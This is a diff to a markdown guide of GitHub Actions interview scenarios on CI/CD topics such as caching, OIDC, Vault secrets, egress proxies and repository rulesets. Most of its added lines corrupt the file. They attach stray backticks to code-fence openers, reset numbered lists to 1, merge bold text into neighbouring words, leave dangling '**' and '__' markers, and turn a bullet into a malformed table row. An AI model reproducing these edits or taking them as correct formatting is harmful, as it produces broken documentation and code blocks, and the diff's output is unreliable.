   Native actions do not support a top-level `retry:` keyword in basic YAML syntax. The production standard is to use a dedicated retry action (like `nick-fields/retry@v3`) or wrap critical network commands in a bash retry function:
-  ```bash
+  ```bash`
   for i in {1..5}; do curl -fsSL https://registry.corp.com && break || sleep 5; done
   ```
 - **Follow-Up Trap & Winning Answer**:
@@ -1452,7 +1453,7 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
 - **Interviewer Evaluates**: DAG execution modeling and dependency failure propagation.
 - **Standout Technical Answer**:
   By default, all jobs execute concurrently in parallel as soon as runners become available. To enforce sequential dependencies, use `needs:`:
-  ```yaml
+  ```yaml`
   jobs:
     lint: ...
     test: ...
@@ -1470,7 +1471,8 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
 - **Standout Technical Answer**:
   On Linux (`ubuntu-latest`), GitHub Actions executes scripts using `bash -e -o pipefail {0}`.
   - `-e`: The shell exits immediately if any command returns a non-zero exit code.
-  - `-o pipefail`: A pipeline returns the exit status of the *last command in the pipe that failed* (e.g., `cat missing.txt | grep foo` fails instead of passing).
+| - `-o pipefail`: A pipeline returns the exit status of the *last command in the pipe that failed* (e.g., `cat missing.txt` | grep foo` fails instead of passing).` |
+| --- | --- |
 - **Follow-Up Trap & Winning Answer**:
   - *Trap*: "What happens on Windows runners if you do not specify a shell?"
   - *Winning Answer*: Windows defaults to `pwsh` (PowerShell Core). If a command fails in PowerShell, execution may not stop unless `$ErrorActionPreference = 'Stop'` is honored, leading to silent pipeline errors.
@@ -1480,7 +1482,7 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
 - **Interviewer Evaluates**: Cost control, resource starvation mitigation, and timeout configurations.
 - **Standout Technical Answer**:
   The default timeout for any job is **360 minutes (6 hours)**. In production, every job must declare `timeout-minutes`:
-  ```yaml
+  ```yaml`
   jobs:
     build:
       runs-on: ubuntu-latest
@@ -1506,7 +1508,7 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
 - **Interviewer Evaluates**: Matrix configuration syntax and filtering rules.
 - **Standout Technical Answer**:
   Use the `exclude` directive under the matrix strategy:
-  ```yaml
+  ```yaml`
   strategy:
     matrix:
       os: [ubuntu-latest, macos-latest]
@@ -1524,7 +1526,7 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
 - **Interviewer Evaluates**: `workflow_dispatch` event schema and dynamic runtime input handling.
 - **Standout Technical Answer**:
   Declare the `workflow_dispatch` trigger with typed inputs:
-  ```yaml
+  ```yaml`
   on:
     workflow_dispatch:
       inputs:
@@ -1559,7 +1561,7 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
 - **Interviewer Evaluates**: Environment file mechanics (`$GITHUB_PATH`) and runner process inheritance.
 - **Standout Technical Answer**:
   Append the directory path to the `$GITHUB_PATH` environment file:
-  ```bash
+  ```bash`
   echo "/opt/custom/bin" >> "$GITHUB_PATH"
   ```
   The `Runner.Worker` process reads this file between steps and prepends the directory to the system `$PATH` environment variable for all future step subshells.
@@ -1609,7 +1611,7 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
   1. A workflow running on `main` can read caches created on `main`.
   2. A workflow running on a feature/PR branch can read caches from its own branch *and* the base branch (`main`).
   3. **A feature/PR branch can NEVER write to or overwrite caches belonging to `main`**.
-  To prevent indirect poisoning, compute cache keys strictly on immutable content hashes (`hashFiles('**/package-lock.json')`), avoid broad `restore-keys` fallback in production build jobs, and mandate `npm ci --ignore-scripts`.
+  To prevent indirect poisoning, compute cache keys strictly on immutable content hashes (`hashFiles('**/package-lock.json')`), avoid broad `restore-keys` fallback in production build jobs, and mandate `npm ci --ignore-scripts`.**
 - **Follow-Up Trap & Winning Answer**:
   - *Trap*: "What happens if a malicious PR updates `package-lock.json` with a backdoor and gets merged?"
   - *Winning Answer*: Once merged into `main`, the post-merge workflow will cache the compromised dependency folder under `main`'s scope, infecting all subsequent runs. To stop this, PR gates must include tools like **Socket.dev**, **Snyk**, or **TruffleHog** to block malicious packages *before* the merge occurs.
@@ -1619,7 +1621,7 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
 - **Interviewer Evaluates**: AWS STS WebIdentity federation, GitHub OIDC claim hierarchies, and IAM condition operators.
 - **Standout Technical Answer**:
   Structure the AWS IAM Role Trust Policy using GitHub's `environment` claim rather than Git branch strings:
-  ```json
+  ```json`
   "Condition": {
     "StringEquals": {
       "token.actions.githubusercontent.com:aud": "https://github.com/my-org",
@@ -1638,7 +1640,7 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
 - **Interviewer Evaluates**: Dynamic test splitting, CI sharding, and matrix optimization.
 - **Standout Technical Answer**:
   Use **test runner sharding** (native to Playwright, Jest, or Cypress) coupled with a static number matrix:
-  ```yaml
+  ```yaml`
   strategy:
     matrix:
       shardIndex: [1, 2, 3, 4, 5, 6, 7, 8, 9, 10]
@@ -1701,7 +1703,7 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
 - **Interviewer Evaluates**: Inter-job state transfer, JSON serialization, and dynamic matrix schema.
 - **Standout Technical Answer**:
   Job A formats its output as a valid JSON array string and exposes it as a job output:
-  ```yaml
+  ```yaml`
   job-a:
     runs-on: ubuntu-latest
     outputs:
@@ -1711,7 +1713,7 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
         run: |
           JSON_ARRAY=$(jq -nc --arg list "svc1 svc2 svc3" '$list | split(" ")')
           echo "matrix=$JSON_ARRAY" >> "$GITHUB_OUTPUT"
-  
+
   job-b:
     needs: job-a
     strategy:
@@ -1743,7 +1745,7 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
   The default `GITHUB_TOKEN` is scoped strictly to the *current* repository and cannot clone other private repositories. To checkout private submodules:
   1. Generate an installation access token from an enterprise **GitHub App** that has read access to all organizational repos, OR use a deploy key.
   2. Pass the token to `actions/checkout`:
-  ```yaml
+  ```yaml`
   - uses: actions/checkout@v4
     with:
       submodules: 'recursive'
@@ -1758,7 +1760,7 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
 - **Interviewer Evaluates**: Container registries, image caching proxies, and runner infrastructure management.
 - **Standout Technical Answer**:
   1. **Immediate**: Authenticate to a Docker Hub paid account using `docker/login-action` in pipelines.
-  2. **Enterprise Architectural Fix**: Never pull directly from public Docker Hub in automated pipelines. Configure a private pull-through cache in your corporate cloud (e.g., **AWS ECR Pull Through Cache** or **Harbor Proxy Cache**). Update the runner daemon's `/etc/docker/daemon.json` with `"registry-mirrors": ["https://mirror.corp.internal"]` so all `docker pull` requests route through your internal mirror without hitting public limits.
+  2. **Enterprise Architectural Fix**: Never pull directly from public Docker Hub in automated pipelines. Configure a private pull-through cache in your corporate cloud (e.g., **AWS ECR Pull Through Cache**or**Harbor Proxy Cache**). Update the runner daemon's `/etc/docker/daemon.json` with `"registry-mirrors": ["https://mirror.corp.internal"]` so all `docker pull` requests route through your internal mirror without hitting public limits.
 - **Follow-Up Trap & Winning Answer**:
   - *Trap*: "Does GitHub Container Registry (ghcr.io) impose the same rate limits?"
   - *Winning Answer*: No. When authenticated using `GITHUB_TOKEN`, pulls from `ghcr.io` do not enforce Docker Hub's 100 pulls/6-hour anonymous limit, making it ideal for internal enterprise base images.
@@ -1768,7 +1770,7 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
 - **Interviewer Evaluates**: GitHub Enterprise audit logs, security forensics, and compliance tracking.
 - **Standout Technical Answer**:
   GitHub Enterprise streams security telemetry to the **Audit Log API** and cloud log destinations (S3, Splunk, Datadog). Search for the `org.secret_access` and `repo.secret_access` event types:
-  ```bash
+  ```bash`
   gh api /orgs/my-org/audit-log -F phrase="action:repo.secret_access"
   ```
   The log entry captures the timestamp, repository, workflow run ID, caller actor, and the specific secret name accessed (the secret value itself is never logged).
@@ -1792,13 +1794,13 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
 - **Interviewer Evaluates**: Concurrency group scoping and queue deadlock dynamics.
 - **Standout Technical Answer**:
   The workflow configured an overly broad concurrency group key:
-  ```yaml
+  ```yaml`
   concurrency:
     group: monorepo-build
   ```
   Because the key is static, only **one single job in the entire repository** can run at any given moment; all other pushes from all other engineers enter a pending queue. If Job A needs an output from a downstream workflow that is also blocked by the same concurrency lock, a pipeline deadlock occurs.
   **Fix**: Always scope concurrency keys granularly:
-  ```yaml
+  ```yaml`
   concurrency:
     group: ${{ github.workflow }}-${{ github.event.pull_request.number || github.ref }}
   ```
@@ -1811,10 +1813,10 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
 - **Interviewer Evaluates**: Virtualization boundaries, container networking, and execution environments.
 - **Standout Technical Answer**:
   - **VM Execution (`runs-on: ubuntu-latest`)**: Steps execute directly on the host VM OS filesystem, sharing the pre-installed tools and environment of that Azure/EC2 instance.
-  - **Container Execution (`container: image: node:20-alpine`)**: The runner daemon spins up a Docker container on the host. All `run:` steps execute **inside that container’s mount and PID namespaces**. The host runner’s workspace is volume-mounted into the container at `/__w/repo/repo`. This guarantees a 100% hermetic, reproducible build environment identical to developer local machines.
+  - **Container Execution (`container: image: node:20-alpine`)**: The runner daemon spins up a Docker container on the host. All `run:` steps execute **inside that container’s mount and PID namespaces**. The host runner’s workspace is volume-mounted into the container at `/__w/repo/repo`. This guarantees a 100% hermetic, reproducible build environment identical to developer local machines.__
 - **Follow-Up Trap & Winning Answer**:
   - *Trap*: "How do actions like `actions/checkout` work when a job runs inside a container?"
-  - *Winning Answer*: The runner dynamically mounts its own internal binary tool directory (`/__t/`) and NodeJS engine into the container, allowing the runner worker on the host to invoke JavaScript actions inside the container namespace.
+  - *Winning Answer*: The runner dynamically mounts its own internal binary tool directory (`/__t/`) and NodeJS engine into the container, allowing the runner worker on the host to invoke JavaScript actions inside the container namespace.__
 
 ### Scenario 34: Managing Ephemeral Port Collisions in CI Integration Tests
 - **Question**: When running multiple integration tests concurrently on a static self-hosted runner, tests fail with `bind: address already in use (port 5432)`. How do you solve this?
@@ -1824,14 +1826,14 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
   **Fixes**:
   1. **Dynamic Port Binding**: Bind tests to ephemeral host ports (`5432:0`) and read the allocated port via Docker inspect.
   2. **Service Containers in User Namespaces**: Use GitHub Actions native `services:` block:
-     ```yaml
+     ```yaml`
      services:
        postgres:
          image: postgres:15
          ports:
            - 5432 # Omitting the host port forces random host port allocation
      ```
-  3. **Migrate to ARC**: Run jobs in dedicated Kubernetes pods where each job has its own isolated localhost network namespace (`Pod IP`).
+  1. **Migrate to ARC**: Run jobs in dedicated Kubernetes pods where each job has its own isolated localhost network namespace (`Pod IP`).
 - **Follow-Up Trap & Winning Answer**:
   - *Trap*: "Can steps communicate with a `services:` container using `localhost`?"
   - *Winning Answer*: If the job runs directly on the VM, yes, via the mapped host port. If the job runs inside a `container:`, both the job and service share an internal bridge network; communication must use the service name (e.g., `postgres:5432`) rather than `localhost`.
@@ -1841,7 +1843,7 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
 - **Interviewer Evaluates**: SLSA framework, supply chain integrity, and GitHub's native attestation engine.
 - **Standout Technical Answer**:
   Use GitHub’s native **Artifact Attestation action** (`actions/attest-build-provenance`):
-  ```yaml
+  ```yaml`
   - name: Generate SLSA Attestation
     uses: actions/attest-build-provenance@v1
     with:
@@ -1851,7 +1853,7 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
 - **Follow-Up Trap & Winning Answer**:
   - *Trap*: "How can an end user verify this attestation before running the binary?"
   - *Winning Answer*: Using the GitHub CLI:
-    ```bash
+    ```bash`
     gh attestation verify bin/payment-service --owner enterprise-org
     ```
 
@@ -1865,12 +1867,12 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
 - **Standout Technical Answer**:
   1. **Immutable Pinning**: Enterprise policy mandates that actions are pinned strictly to 40-character commit SHAs, never mutable tags (`@v2`). The attacker’s tag update has zero effect on our builds.
   2. **Minimal Default Permissions**: The top-level workflow declares:
-     ```yaml
+     ```yaml`
      permissions: {}
      ```
      Even if the compromised action exfiltrates the `GITHUB_TOKEN`, the token possesses zero permissions (cannot push code, create releases, or read other repos).
-  3. **Enterprise Action Allow-Lists**: Only pre-forked, audited actions stored inside our internal GitHub enterprise organization are permitted to execute.
-  4. **Egress Firewall Filtering**: Self-hosted runner pods operate behind an egress proxy (e.g., Squid/Cilium) blocking all outbound traffic except pre-whitelisted internal and cloud endpoints.
+  1. **Enterprise Action Allow-Lists**: Only pre-forked, audited actions stored inside our internal GitHub enterprise organization are permitted to execute.
+  2. **Egress Firewall Filtering**: Self-hosted runner pods operate behind an egress proxy (e.g., Squid/Cilium) blocking all outbound traffic except pre-whitelisted internal and cloud endpoints.
 - **Follow-Up Trap & Winning Answer**:
   - *Trap*: "What prevents a developer from adding `permissions: write-all` to bypass your restrictions?"
   - *Winning Answer*: Organization-level **Repository Rulesets** enforce that no workflow with escalated permissions can merge into protected branches without Platform Security team approval.
@@ -1892,7 +1894,7 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
 - **Interviewer Evaluates**: GitOps event propagation, webhook filtering, and CI loop mitigation.
 - **Standout Technical Answer**:
   1. **Commit Author Filtering**: When the CI workflow commits to the GitOps repo, use a dedicated machine identity (`git config user.name "ci-bot"`). Configure the workflow trigger to ignore pushes from this actor:
-     ```yaml
+     ```yaml`
      on:
        push:
          branches: [ main ]
@@ -1900,8 +1902,8 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
        deploy:
          if: github.actor != 'ci-bot'
      ```
-  2. **Skip Directives**: Append `[skip ci]` or `[no ci]` to the automated Git commit message. GitHub Actions natively detects these strings in the commit header and drops the trigger event at the gateway.
-  3. **Repository Decoupling**: Application source code and Helm deployment configurations must live in separate repositories. CI triggers on App Repo pushes; ArgoCD watches the Config Repo.
+  1. **Skip Directives**: Append `[skip ci]` or `[no ci]` to the automated Git commit message. GitHub Actions natively detects these strings in the commit header and drops the trigger event at the gateway.
+  2. **Repository Decoupling**: Application source code and Helm deployment configurations must live in separate repositories. CI triggers on App Repo pushes; ArgoCD watches the Config Repo.
 - **Follow-Up Trap & Winning Answer**:
   - *Trap*: "Does pushing using the default `secrets.GITHUB_TOKEN` trigger downstream workflows by default?"
   - *Winning Answer*: No. By architectural design, events triggered by `GITHUB_TOKEN` **do not create new workflow runs**. This is GitHub’s built-in safeguard against accidental infinite recursion. Loops only happen if developers mistakenly use a PAT or GitHub App token for the commit.
@@ -1939,14 +1941,14 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
   1. **Shallow Clone**: Configure `fetch-depth: 1` to download only the target commit SHA, omitting 15 years of commit history.
   2. **Blobless / Treeless Clones**: Use Git partial clone: `git clone --filter=blob:none`. It downloads the full commit tree but fetches file blobs on-demand only when accessed.
   3. **Sparse Checkout**: If the job only tests the `services/auth` microservice, use Git sparse checkout to download only that subdirectory:
-     ```yaml
+     ```yaml`
      - uses: actions/checkout@v4
        with:
          sparse-checkout: |
            services/auth
            shared/lib
      ```
-  4. **Persistent Workspace Caching**: On self-hosted runners, maintain a persistent pre-cloned bare repository on a local NVMe drive and run `git fetch` instead of cloning from scratch.
+  1. **Persistent Workspace Caching**: On self-hosted runners, maintain a persistent pre-cloned bare repository on a local NVMe drive and run `git fetch` instead of cloning from scratch.
 - **Follow-Up Trap & Winning Answer**:
   - *Trap*: "What breaks if you use `fetch-depth: 1` in a SonarQube or code analysis workflow?"
   - *Winning Answer*: Static analysis tools that calculate PR code churn, new code metrics, or `git blame` tracking fail because the git history graph is missing. For these specific jobs, you must set `fetch-depth: 0` (full fetch).
@@ -1980,7 +1982,7 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
 - **Question**: How do you architect a multi-tiered defense that blocks developers from pushing secrets, but also detects leaked secrets if someone bypasses local git hooks?
 - **Interviewer Evaluates**: Layered defense, client vs server git hooks, and GitHub Secret Scanning.
 - **Standout Technical Answer**:
-  1. **Tier 1 (Client)**: Distribute a standardized `pre-commit` framework across developers with **TruffleHog** or **Gitleaks** to catch credentials locally before a commit is created.
+  1. **Tier 1 (Client)**: Distribute a standardized `pre-commit` framework across developers with **TruffleHog**or**Gitleaks** to catch credentials locally before a commit is created.
   2. **Tier 2 (Platform Gateway)**: Enable **GitHub Enterprise Secret Scanning with Push Protection**. If a developer bypasses local hooks and runs `git push`, GitHub’s server-side pre-receive hook inspects the commit delta in memory. If a known token signature (AWS, Slack, Stripe) is found, the push is rejected over SSH/HTTPS before reaching the repository.
   3. **Tier 3 (Automated Remediation)**: If a secret is committed in an unblocked format, GitHub’s background scanner notifies the provider (e.g., AWS) via webhook to automatically revoke the credential within seconds.
 - **Follow-Up Trap & Winning Answer**:
@@ -2004,13 +2006,13 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
 - **Standout Technical Answer**:
   1. Configure Vault’s **JWT Auth Method** with GitHub’s OIDC discovery URL (`https://token.actions.githubusercontent.com`).
   2. Create a Vault role mapping bound to the repository:
-     ```hcl
+     ```hcl`
      bound_claims = {
        "iss"  = "https://token.actions.githubusercontent.com"
        "sub"  = "repo:enterprise-org/payment-service:environment:production"
      }
      ```
-  3. In the workflow, use `hashicorp/vault-action` to exchange the GitHub OIDC token for a Vault token, then query Vault's database secrets engine (`database/creds/payment-db`). Vault generates a single-use PostgreSQL username/password with a 30-minute TTL and returns it to the runner.
+  1. In the workflow, use `hashicorp/vault-action` to exchange the GitHub OIDC token for a Vault token, then query Vault's database secrets engine (`database/creds/payment-db`). Vault generates a single-use PostgreSQL username/password with a 30-minute TTL and returns it to the runner.
 - **Follow-Up Trap & Winning Answer**:
   - *Trap*: "What happens to the database credentials if the workflow crashes midway?"
   - *Winning Answer*: Because the credentials have an explicit Vault lease (30 minutes), Vault automatically revokes the database user in PostgreSQL when the lease expires, preventing credential accumulation.
@@ -2020,13 +2022,13 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
 - **Interviewer Evaluates**: Object storage lifecycles, artifact management, and cost optimization.
 - **Standout Technical Answer**:
   1. **Reduce Retention**: Lower default artifact retention from 90 days to 3 days in repository settings:
-     ```yaml
+     ```yaml`
      - uses: actions/upload-artifact@v4
        with:
          retention-days: 1
      ```
-  2. **External S3 Object Storage**: Bypass GitHub's artifact storage entirely for massive builds. Use `aws s3 cp` or an action like `shallwefootball/s3-upload-action` to stream artifacts directly into an enterprise Amazon S3 bucket configured with **S3 Lifecycle Rules** (transition to Glacier after 7 days, purge after 14 days).
-  3. **Ephemeral Inter-Job Sharing**: For sharing files strictly between jobs in the same run, use lightweight network volume mounts on self-hosted Kubernetes runners instead of uploading to GitHub blob storage.
+  1. **External S3 Object Storage**: Bypass GitHub's artifact storage entirely for massive builds. Use `aws s3 cp` or an action like `shallwefootball/s3-upload-action` to stream artifacts directly into an enterprise Amazon S3 bucket configured with **S3 Lifecycle Rules** (transition to Glacier after 7 days, purge after 14 days).
+  2. **Ephemeral Inter-Job Sharing**: For sharing files strictly between jobs in the same run, use lightweight network volume mounts on self-hosted Kubernetes runners instead of uploading to GitHub blob storage.
 - **Follow-Up Trap & Winning Answer**:
   - *Trap*: "Can you delete an artifact via API as soon as the downstream job finishes with it?"
   - *Winning Answer*: Yes. The downstream job can invoke the GitHub REST API (`DELETE /repos/{owner}/{repo}/actions/artifacts/{artifact_id}`) to purge the artifact immediately upon download, saving storage costs.
@@ -2048,16 +2050,16 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
   1. Place runner VMs/Pods in private subnets with **zero NAT Gateway routes** to the internet.
   2. Deploy an enterprise forward proxy (e.g., Squid or Envoy) with TLS inspection or strict domain whitelisting.
   3. Configure the runner daemon’s `.env` with proxy variables:
-     ```text
+     ```text`
      https_proxy=http://proxy.corp.internal:3128
      no_proxy=localhost,127.0.0.1,corp.internal
      ```
-  4. Whitelist only GitHub’s mandatory hostnames on the proxy:
+  1. Whitelist only GitHub’s mandatory hostnames on the proxy:
      - `github.com`
      - `api.github.com`
      - `*.actions.githubusercontent.com`
      - `*.blob.core.windows.net` (Azure storage for logs and artifacts)
-  5. Internal dependencies (npm, pip, docker) must route exclusively to internal Nexus/Artifactory mirrors.
+  2. Internal dependencies (npm, pip, docker) must route exclusively to internal Nexus/Artifactory mirrors.
 - **Follow-Up Trap & Winning Answer**:
   - *Trap*: "Can GitHub Enterprise Cloud runners connect directly over AWS DirectConnect or Azure ExpressRoute?"
   - *Winning Answer*: Yes, using **GitHub Enterprise Cloud Private Networking**, where GitHub provisions dedicated runners directly inside an Azure VNet peered with your corporate DirectConnect gateway.
@@ -2070,7 +2072,7 @@ Developers triggered workflows compiling 5GB machine learning Docker images. Bec
   - **On `workflow_dispatch`**: The workflow executes in the security context of the user who manually triggered it, running directly on the branch they selected. Because it is an internal repository execution, the workflow's explicit `permissions: contents: write` declaration is **honored in full**. The step executes with write authority and pushes the unreviewed code directly to `main`.
 - **Follow-Up Trap & Winning Answer**:
   - *Trap*: "How do you permanently block this privilege escalation vector across the entire organization?"
-  - *Winning Answer*: Implement **Repository Rulesets** targeting the `main` branch that enforce "Block force pushes" and "Require a pull request before merging" with **zero bypasses allowed**, even for users with admin roles or privileged tokens. When rulesets are enforced, raw Git push API calls fail regardless of the token's write scopes.
+  - *Winning Answer*: Implement **Repository Rulesets**targeting the `main` branch that enforce "Block force pushes" and "Require a pull request before merging" with**zero bypasses allowed**, even for users with admin roles or privileged tokens. When rulesets are enforced, raw Git push API calls fail regardless of the token's write scopes.
 
 ---
 
